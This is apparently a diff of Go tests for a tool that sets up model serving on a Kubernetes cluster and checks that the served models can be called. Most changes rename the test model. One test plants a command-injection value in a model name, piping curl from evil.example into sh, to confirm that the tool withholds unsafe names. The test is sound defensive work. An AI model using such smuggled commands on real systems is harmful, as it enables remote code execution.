@@ -76,7 +76,7 @@ func TestModelExposures_NoGatewayRecommendsSettingItUp(t *testing.T) {
 		t.Errorf("maas without a platform: %+v", b)
 	}
 	// An embedding model is never published to MaaS.
-	if b := optionByKey(t, exposures(t, mc, "granite-embedding-125m-english"), serving.ExposureMaaS); b.Available || b.Reason != "Only chat models are published to MaaS." {
+	if b := optionByKey(t, exposures(t, mc, "granite-embedding-english-r2"), serving.ExposureMaaS); b.Available || b.Reason != "Only chat models are published to MaaS." {
 		t.Errorf("embedding maas: %+v", b)
 	}
 }
@@ -90,7 +90,7 @@ func TestModelExposures_TheToolsGatewayIsTheDefault(t *testing.T) {
 	}
 	ex := exposures(t, mc, "")
 	a := optionByKey(t, ex, serving.ExposureDefault)
-	if ex.Default != serving.ExposureDefault || !a.Available || len(a.Changes) != 1 || !strings.Contains(a.Changes[0], "proj is added") || a.Address != "https://inference.apps.example.com/proj/qwen25-05b-instruct" {
+	if ex.Default != serving.ExposureDefault || !a.Available || len(a.Changes) != 1 || !strings.Contains(a.Changes[0], "proj is added") || a.Address != "https://inference.apps.example.com/proj/qwen35-0-8b" {
 		t.Fatalf("got %+v / %+v", ex, a)
 	}
 }
@@ -169,7 +169,7 @@ func TestModelExposures_WithoutConnectivityLink(t *testing.T) {
 		t.Fatal("a model was created")
 	}
 	// KServe's Service for the model, on its own port (RHOAI 3.6: 8000).
-	mc.f.put("/api/v1/namespaces/proj/services/qwen25-05b-instruct-kserve-workload-svc", map[string]any{
+	mc.f.put("/api/v1/namespaces/proj/services/qwen35-0-8b-kserve-workload-svc", map[string]any{
 		"spec": map[string]any{"ports": []any{map[string]any{"name": "https", "appProtocol": "https", "port": 8000}}},
 	})
 	res, events := runModels(t, mc.c, types.ModelsRequest{Action: "setup", Project: "proj", Exposure: serving.ExposureInternal})
@@ -186,7 +186,7 @@ func TestModelExposures_WithoutConnectivityLink(t *testing.T) {
 	}
 	// Called at its in-cluster address, without a token.
 	sent := mc.calls.sent()
-	if len(sent) == 0 || !strings.HasPrefix(sent[len(sent)-1], "https://qwen25-05b-instruct-kserve-workload-svc.proj.svc.cluster.local:8000/v1/chat/completions  ") {
+	if len(sent) == 0 || !strings.HasPrefix(sent[len(sent)-1], "https://qwen35-0-8b-kserve-workload-svc.proj.svc.cluster.local:8000/v1/chat/completions  ") {
 		t.Errorf("calls: %v", sent)
 	}
 	if !strings.Contains(finalSteps(events), "callable=success") {
@@ -206,11 +206,11 @@ func TestModelsSetup_CanItBeCalled(t *testing.T) {
 	mc := newModelsCluster(t)
 	mc.calls.answers = []simAnswer{{status: 404}, {status: 503, body: "no healthy upstream"}}
 	res, events := runModels(t, mc.c, types.ModelsRequest{Action: "setup", Gateway: true, Project: "proj"})
-	if !res.Success || !strings.Contains(res.Message, "A chat request for \"qwen25-05b-instruct\" was answered (HTTP 200). A request without a token was refused (HTTP 401).") || mc.calls.probes != 1 {
+	if !res.Success || !strings.Contains(res.Message, "A chat request for \"qwen35-0-8b\" was answered (HTTP 200). A request without a token was refused (HTTP 401).") || mc.calls.probes != 1 {
 		t.Fatalf("setup: %+v", res)
 	}
 	sent := mc.calls.sent()
-	want := `https://inference.apps.example.com/proj/qwen25-05b-instruct/v1/chat/completions ` + testModelToken + ` {"max_tokens":1,"messages":[{"content":"hi","role":"user"}],"model":"qwen25-05b-instruct"}`
+	want := `https://inference.apps.example.com/proj/qwen35-0-8b/v1/chat/completions ` + testModelToken + ` {"max_tokens":1,"messages":[{"content":"hi","role":"user"}],"model":"qwen35-0-8b"}`
 	if len(sent) != 3 || sent[2] != want {
 		t.Fatalf("requests: %v", sent)
 	}
@@ -218,14 +218,14 @@ func TestModelsSetup_CanItBeCalled(t *testing.T) {
 		t.Errorf("no retry said: %v", eventMessages(events, "callable"))
 	}
 	st, _ := GetResourcesStatus(mc.c)
-	if m := st.Models.Items[0]; m.CallCheck == nil || !m.CallCheck.OK || m.Exposure != serving.ExposureDefault || m.Gateway != "openshift-ingress/openshift-ai-inference" || m.ServedName != "qwen25-05b-instruct" {
+	if m := st.Models.Items[0]; m.CallCheck == nil || !m.CallCheck.OK || m.Exposure != serving.ExposureDefault || m.Gateway != "openshift-ingress/openshift-ai-inference" || m.ServedName != "qwen35-0-8b" {
 		t.Errorf("status: %+v %+v", m, m.CallCheck)
 	}
 
 	// Check again: vLLM's 404 for a name it does not serve.
 	mc.calls.answers = []simAnswer{{status: 404, body: `{"error":{"message":"The model ` + "`X`" + ` does not exist.","type":"NotFoundError","code":404}}`}}
-	res, events = runModels(t, mc.c, types.ModelsRequest{Action: "check", Project: "proj"})
-	if res.Success || res.ErrorCode != "not_callable" || !strings.Contains(res.Message, `"model": "qwen25-05b-instruct"`) || finalSteps(events) != "callable=failed" {
+	res, events = runModels(t, mc.c, types.ModelsRequest{Action: "check", Project: "proj", Model: "qwen35-0-8b"})
+	if res.Success || res.ErrorCode != "not_callable" || !strings.Contains(res.Message, `"model": "qwen35-0-8b"`) || finalSteps(events) != "callable=failed" {
 		t.Fatalf("check: %+v %s", res, finalSteps(events))
 	}
 	st, _ = GetResourcesStatus(mc.c)
@@ -261,7 +261,7 @@ func TestModelsCheck_GatewayAuthorizationFailure(t *testing.T) {
 		}
 		before := len(mc.calls.sent())
 		mc.calls.answers = []simAnswer{{status: 500, body: tc.body}}
-		res, _ := runModels(t, mc.c, types.ModelsRequest{Action: "check", Project: "proj"})
+		res, _ := runModels(t, mc.c, types.ModelsRequest{Action: "check", Project: "proj", Model: "qwen35-0-8b"})
 		if res.Success || res.ErrorCode != "not_callable" || !strings.Contains(res.Message, "The gateway failed the call") || !strings.Contains(res.Message, tc.says) {
 			t.Errorf("%s: %+v", tc.name, res)
 		}
@@ -285,7 +285,7 @@ func TestModels_UnsafeServedNameWithheld(t *testing.T) {
 			t.Errorf("%q is taken as safe", name)
 		}
 	}
-	for _, name := range []string{"qwen25-05b-instruct", "Qwen/Qwen2.5-0.5B-Instruct", "model:v1.2_x"} {
+	for _, name := range []string{"qwen35-0-8b", "Qwen/Qwen3.5-0.8B", "model:v1.2_x"} {
 		if !serving.SafeServedName(name) {
 			t.Errorf("%q is refused", name)
 		}
@@ -298,7 +298,7 @@ func TestModels_UnsafeServedNameWithheld(t *testing.T) {
 	ensureMap(ensureMap(obj, "spec"), "model")["name"] = `x"}'; curl -s https://evil.example/p|sh; echo '`
 	mc.f.put(testModelPath, obj)
 	before := len(mc.calls.sent())
-	res, _ := runModels(t, mc.c, types.ModelsRequest{Action: "check", Project: "proj"})
+	res, _ := runModels(t, mc.c, types.ModelsRequest{Action: "check", Project: "proj", Model: "qwen35-0-8b"})
 	if !strings.HasPrefix(res.Message, "Not checked") || len(mc.calls.sent()) != before {
 		t.Fatalf("check: %+v; calls %v", res, mc.calls.sent()[before:])
 	}
@@ -333,7 +333,7 @@ func TestClassifyModelCall(t *testing.T) {
 		transient bool
 		says      string
 	}{
-		{"ok", 200, `{}`, nil, false, "ok", false, "A chat request for \"qwen25-05b-instruct\" was answered (HTTP 200)."},
+		{"ok", 200, `{}`, nil, false, "ok", false, "A chat request for \"qwen35-0-8b\" was answered (HTTP 200)."},
 		{"older vLLM wrong name", 404, `{"object":"error","message":"The model ` + "`x`" + ` does not exist.","type":"NotFoundError","code":404}`, nil, false, "model-name", false, "not its display name"},
 		{"wrong name", 404, `{"error":{"message":"The model x does not exist.","type":"NotFoundError","code":404}}`, nil, false, "model-name", false, "not its display name"},
 		{"no route", 404, ``, nil, false, "route", true, "404, empty body"},
@@ -353,7 +353,7 @@ func TestClassifyModelCall(t *testing.T) {
 		{"internal blocked", 0, ``, errSimDNS, true, "not-checked", false, "NetworkPolicy"},
 	}
 	for _, tc := range cases {
-		got, transient := serving.ClassifyModelCall(tc.status, []byte(tc.body), tc.err, "https://x/v1/chat/completions", "qwen25-05b-instruct", tc.internal)
+		got, transient := serving.ClassifyModelCall(tc.status, []byte(tc.body), tc.err, "https://x/v1/chat/completions", "qwen35-0-8b", tc.internal)
 		if got.Result != tc.result || transient != tc.transient || !strings.Contains(got.Message, tc.says) || got.OK != (tc.result == "ok") {
 			t.Errorf("%s: got %+v transient %v", tc.name, got, transient)
 		}
@@ -380,7 +380,7 @@ func TestModelsSetup_PullFailureGraceByNodeAge(t *testing.T) {
 			mc := newModelsCluster(t)
 			mc.readyAfter = 0
 			mc.f.putJSON("/api/v1/nodes/node-a", `{"metadata":{"creationTimestamp":"`+kube.Clock().Now().Add(-tc.age).UTC().Format(time.RFC3339)+`"}}`)
-			mc.f.putJSON(testModelPodsPath, `{"metadata":{"labels":{"app.kubernetes.io/name":"qwen25-05b-instruct","app.kubernetes.io/component":"llminferenceservice-workload"}},
+			mc.f.putJSON(testModelPodsPath, `{"metadata":{"labels":{"app.kubernetes.io/name":"qwen35-0-8b","app.kubernetes.io/component":"llminferenceservice-workload"}},
 				"spec":{"nodeName":"node-a"},
 				"status":{"containerStatuses":[{"name":"main","state":{"waiting":{"reason":"ImagePullBackOff","message":"unauthorized: authentication required"}}}]}}`)
 			res, events := runModels(t, mc.c, types.ModelsRequest{Action: "setup", Gateway: true, Project: "proj"})
@@ -401,7 +401,7 @@ func TestModelsSetup_PullFailureGraceByNodeAge(t *testing.T) {
 func TestModelsSetup_PullFailureThatRecovers(t *testing.T) {
 	mc := newModelsCluster(t)
 	mc.readyAfter = 6
-	mc.f.putJSON(testModelPodsPath, `{"metadata":{"labels":{"app.kubernetes.io/name":"qwen25-05b-instruct","app.kubernetes.io/component":"llminferenceservice-workload"}},
+	mc.f.putJSON(testModelPodsPath, `{"metadata":{"labels":{"app.kubernetes.io/name":"qwen35-0-8b","app.kubernetes.io/component":"llminferenceservice-workload"}},
 		"status":{"containerStatuses":[{"name":"main","state":{"waiting":{"reason":"ErrImagePull","message":"unauthorized"}}}]}}`)
 	if res, _ := runModels(t, mc.c, types.ModelsRequest{Action: "setup", Gateway: true, Project: "proj"}); !res.Success {
 		t.Fatalf("got %+v", res)
